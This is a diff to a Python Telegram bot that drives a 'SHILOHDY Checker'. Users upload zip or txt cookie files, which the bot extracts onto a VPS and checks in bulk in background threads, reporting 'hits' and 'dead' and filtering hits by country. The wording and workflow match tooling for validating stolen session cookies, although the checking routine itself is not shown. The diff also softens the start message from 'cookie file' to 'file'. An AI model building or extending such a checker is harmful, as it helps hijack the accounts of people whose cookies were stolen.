-                        send_telegram(bot_token, chat_id, f"Check complete. Hits: <b>{res['counts']['hits']}</b>", reply_markup=_main_menu_keyboard())
+                            target, files = extract_zip_into_vps(saved_path)
+                            send_telegram(bot_token, chat_id, f"Extracted <b>{len(files)}</b> file(s) to <code>{target}</code>.")
+                        threading.Thread(
+                            target=_run_animated_check,
+                            args=(bot_token, chat_id, target, state, config),
+                            daemon=True,
+                        ).start()
                     continue
 
                 text = (msg.get("text") or "").strip()
                 if text.startswith("/start"):
-                    send_telegram(bot_token, chat_id, "<b>SHILOHDY Checker UI</b>\nSend a <code>.zip</code> or <code>.txt</code> cookie file or use the controls below.", reply_markup=_main_menu_keyboard())
+                    send_telegram(bot_token, chat_id, "<b>SHILOHDY Checker UI</b>\nSend a <code>.zip</code> or <code>.txt</code> file or use the buttons below.", reply_markup=_main_menu_keyboard(state))
+                elif text.startswith("/hits"):
+                    files = list_hit_files(country_filter=state["country"])
+                    send_telegram(bot_token, chat_id, f"<b>Hit Files</b> — {len(files)} found", reply_markup=_hits_browser_keyboard(files, "ALL", 0))
+                elif text.startswith("/effects"):
+                    send_telegram(bot_token, chat_id, "<b>Select Button Message Effect</b>", reply_markup=_effects_keyboard(state["effect_key"]))
                 elif text.startswith("/country"):
                     parts = text.split(maxsplit=1)
                     state["country"] = (parts[1].strip().upper() if len(parts) > 1 else "ALL")
@@ -1703,8 +1945,11 @@ def run_telegram_ui_loop(config):
                     lines = [f"<b>VPS Hits ({RESULTS_ROOT}/hits)</b>"] + [f"• {k}: <code>{v}</code>" for k, v in counts.items()]
                     send_telegram(bot_token, chat_id, "\n".join(lines))
                 elif text.startswith("/check"):
-                    res = check_cookies(HITS_WATCH_DIR, num_threads=state["threads"], config=config, country_filter=state["country"])
-                    send_telegram(bot_token, chat_id, f"Done. Hits: <b>{res['counts']['hits']}</b> | Dead: <b>{res['counts']['dead']}</b>")
+                    threading.Thread(
+                        target=_run_animated_check,
+                        args=(bot_token, chat_id, HITS_WATCH_DIR, state, config),
+                        daemon=True,
+                    ).start()
         except Exception:
             time.sleep(3)
 
@@ -1725,8 +1970,7 @@ def start_health_server():
     host = os.environ.get("HEALTH_HOST", "0.0.0.0")
     port = _env_int("PORT", 10000)
     server = ThreadingHTTPServer((host, port), _HealthHandler)
-    t = threading.Thread(target=server.serve_forever, daemon=True)
-    t.start()
+    threading.Thread(target=server.serve_forever, daemon=True).start()
     return server
 
 def main():
